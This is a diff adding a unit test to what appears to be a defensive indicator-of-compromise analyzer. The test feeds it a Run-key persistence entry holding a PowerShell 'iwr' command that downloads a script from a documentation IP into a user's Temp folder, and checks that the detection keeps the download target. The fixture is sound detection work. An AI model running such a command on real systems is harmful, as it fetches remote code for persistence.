@@ -443,6 +443,18 @@ public sealed class LiveIocAnalyzerTests
     }
 
     [Fact]
+    public async Task A_download_command_finding_carries_the_destination_even_when_the_subject_excerpt_is_cut()
+    {
+        var cmd = "powershell iwr http://198.51.100.7/" + new string('q', 400) + " -OutFile C:\\Users\\raj\\AppData\\Local\\Temp\\a.ps1";
+        var fact = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
+            new Dictionary<string, string?> { ["type"] = "Run", ["name"] = "n", ["target"] = cmd });
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(new List<Fact> { fact }, null), CancellationToken.None);
+        var finding = Assert.Single(findings, f => f.SubArtifact == "Suspicious Command Behaviour");
+        Assert.DoesNotContain("a.ps1", finding.Fields["subject"]);
+        Assert.Equal("/users/raj/appdata/local/temp/a.ps1", finding.Fields["download_target"]);
+    }
+
+    [Fact]
     public async Task An_ordinary_persistence_entry_raises_no_behaviour_finding()
     {
         var fact = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
